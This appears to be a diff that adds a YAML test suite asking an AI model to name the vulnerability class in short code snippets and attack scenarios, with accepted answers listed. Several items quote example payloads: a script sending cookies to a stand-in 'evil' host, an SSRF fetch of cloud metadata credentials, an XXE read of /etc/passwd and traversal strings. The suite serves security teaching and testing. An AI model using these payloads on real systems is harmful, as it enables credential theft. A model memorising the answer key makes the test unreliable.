@@ -1,0 +1,95 @@
+name: OWASP & Vulnerability Class Identification
+description: Given a code or scenario snippet, identify the vulnerability class.
+system_prompt: |
+  You are a senior application security engineer. Given the snippet or
+  scenario, name the *primary* vulnerability class involved. Use the common
+  industry term (e.g. "SQL injection", "SSRF", "XXE", "IDOR"). Be concise.
+
+tests:
+  - name: sqli-classic
+    prompt: |
+      Identify the vulnerability:
+
+        query = "SELECT * FROM users WHERE name = '" + user_input + "'"
+        db.execute(query)
+    answers: ["SQL injection", "SQLi"]
+    negative_answers: ["XSS", "command injection"]
+
+  - name: stored-xss
+    prompt: |
+      A web app stores user comments in the database and renders them as raw HTML
+      with no escaping. Attacker submits `<script>fetch('//evil/?c='+document.cookie)</script>`
+      and every visitor's session cookie is exfiltrated. What is this?
+    answers: ["stored XSS", "persistent XSS", "cross-site scripting"]
+    negative_answers: ["reflected XSS", "CSRF"]
+
+  - name: ssrf
+    prompt: |
+      A "URL preview" endpoint takes any user-supplied URL and fetches it server-side.
+      An attacker submits `http://169.254.169.254/latest/meta-data/iam/security-credentials/`
+      and receives AWS instance credentials in the preview body. Name the vulnerability class.
+    answers: ["SSRF", "server-side request forgery"]
+
+  - name: xxe
+    prompt: |
+      A SOAP endpoint parses untrusted XML with default settings. Attackers
+      submit a payload referencing `<!ENTITY xxe SYSTEM "file:///etc/passwd">`
+      and the response echoes the file contents.
+    answers: ["XXE", "XML external entity"]
+
+  - name: idor
+    prompt: |
+      `GET /api/invoices/12345` returns the invoice for the requesting user. Changing the
+      ID to `12346` returns another customer's invoice with no auth check.
+    answers: ["IDOR", "insecure direct object reference", "broken access control", "BOLA"]
+
+  - name: command-injection
+    prompt: |
+      Vulnerability:
+        os.system("ping -c 1 " + user_input)
+    answers: ["command injection", "OS command injection", "shell injection"]
+    negative_answers: ["SQL injection", "path traversal"]
+
+  - name: path-traversal
+    prompt: |
+      A file download endpoint does `open("/var/www/uploads/" + request.GET['file'])`
+      with no normalization. Attacker requests `?file=../../etc/passwd`.
+    answers: ["path traversal", "directory traversal", "LFI", "local file inclusion"]
+
+  - name: deserialization
+    prompt: |
+      A Java service calls `ObjectInputStream.readObject()` on attacker-controlled
+      bytes from a cookie. A gadget chain results in remote code execution.
+    answers: ["insecure deserialization", "unsafe deserialization", "deserialization"]
+
+  - name: csrf
+    prompt: |
+      A bank's "transfer funds" endpoint accepts a POST with no anti-forgery
+      token. An attacker tricks a logged-in victim into visiting a page with a
+      hidden auto-submitting form pointing at the endpoint.
+    answers: ["CSRF", "cross-site request forgery"]
+    negative_answers: ["XSS", "clickjacking"]
+
+  - name: open-redirect
+    prompt: |
+      `GET /login?next=//evil.com` issues `Location: //evil.com` after auth, with
+      no validation that `next` is a same-origin path.
+    answers: ["open redirect", "unvalidated redirect"]
+
+  - name: timing-side-channel
+    prompt: |
+      Token comparison uses `==` on strings. Attacker observes that requests with
+      tokens whose first character matches the real token take measurably longer.
+    answers: ["timing attack", "timing side-channel", "timing side channel", "non-constant time comparison"]
+
+  - name: race-condition-toctou
+    prompt: |
+      A privileged setuid binary checks `access(path, R_OK)` and then later does
+      `open(path, O_RDONLY)`. An attacker swaps the symlink between the two calls.
+    answers: ["TOCTOU", "time-of-check to time-of-use", "race condition"]
+
+  - name: prototype-pollution
+    prompt: |
+      A Node.js library deep-merges arbitrary user JSON into an internal config
+      object without filtering keys named `__proto__` or `constructor.prototype`.
+    answers: ["prototype pollution"]
